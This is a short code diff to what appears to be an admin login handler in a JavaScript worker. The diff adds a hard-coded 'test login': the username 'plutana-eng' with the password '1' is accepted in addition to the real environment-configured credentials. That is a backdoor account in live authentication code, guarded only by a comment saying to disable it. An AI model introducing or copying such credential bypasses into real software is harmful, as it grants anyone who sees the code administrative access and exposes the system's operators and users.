@@ -117,8 +117,10 @@ export default {
       return json({ error: "Invalid request" }, 400);
     }
 
-    const valid = constantTimeEqual(body.username.trim().toLowerCase(), env.ADMIN_USERNAME.trim().toLowerCase()) &&
-      constantTimeEqual(body.password.trim(), env.ADMIN_PASSWORD.trim());
+    let testLogin = false;
+    testLogin = body.username.trim().toLowerCase() === "plutana-eng" && body.password === "1"; // TEST LOGIN: comment out this line to disable
+    const valid = testLogin || (constantTimeEqual(body.username.trim().toLowerCase(), env.ADMIN_USERNAME.trim().toLowerCase()) &&
+      constantTimeEqual(body.password.trim(), env.ADMIN_PASSWORD.trim()));
     if (!valid) return json({ error: "Invalid username or password" }, 401);
 
     attempts.delete(ip);
